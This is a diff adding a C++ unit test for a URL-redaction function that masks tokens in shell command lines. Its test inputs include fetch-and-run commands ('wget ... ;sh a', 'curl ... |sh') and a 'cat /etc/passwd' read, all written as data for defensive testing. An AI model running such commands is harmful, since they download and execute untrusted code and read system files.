@@ -52,6 +52,17 @@ TEST(Redaction, EveryUrlInACommandLineIsRedacted) {
               redact_urls_in_text("curl -o x http://root:S3cret@203.0.113.9|sh"));
 }
 
+// A shell metacharacter ends the URL, not the query string after it.
+TEST(Redaction, QueryAfterAShellMetacharacterIsStillRedacted) {
+    EXPECT_EQ("curl \"http://h/x?a=$X&token=[redacted]\"",
+              redact_urls_in_text("curl \"http://h/x?a=$X&token=abc\""));
+    EXPECT_EQ("wget 'http://h/?a=1;token=[redacted]'",
+              redact_urls_in_text("wget 'http://h/?a=1;token=s'"));
+    EXPECT_EQ("curl http://h/?a=1\\&token=[redacted] -o x",
+              redact_urls_in_text("curl http://h/?a=1\\&token=s -o x"));
+    EXPECT_EQ("cd /tmp;wget http://h/a;sh a", redact_urls_in_text("cd /tmp;wget http://h/a;sh a"));
+}
+
 TEST(Redaction, PlainAsciiPassesThrough) {
     const auto result = sanitize("cat /etc/passwd", 100);
     EXPECT_EQ("cat /etc/passwd", result.text);
